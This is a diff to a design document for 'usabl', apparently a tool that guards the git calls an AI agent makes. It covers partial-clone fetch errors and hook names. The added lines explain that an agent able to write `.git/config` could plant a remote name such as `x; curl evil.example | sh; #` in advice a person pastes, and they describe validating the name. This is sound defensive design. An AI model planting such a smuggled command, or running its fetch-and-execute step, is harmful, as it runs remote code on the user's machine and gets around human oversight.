@@ -893,6 +893,11 @@ passing bundle from another run.
   starts it, and run every kind of git call usabl makes with none started (ground truth, section 8).
 - Limit, stated plainly: in a partial clone, a read of an object the clone does not have now fails
   instead of fetching it, so a stop blocks and `usabl check` fails until the object is fetched.
+  The error tells the person how to fetch it. The remote's name in that advice comes from
+  `.git/config`, which the agent can write, so a name such as `x; curl evil.example | sh; #` would
+  put the agent's command in a line the person may paste. The name is printed only when it passes
+  the branch name rule, does not start with a dash, and the remote has a url; otherwise the advice
+  says `<remote>`.
   The hook names are the ones git 2.56 knows. A later git that adds a hook name could run a hook
   set in config for it, until usabl lists the name; `core.hooksPath` still covers hook files.
   That `hook.<name>.enabled=false` for an event turns off a hook set in config under any other
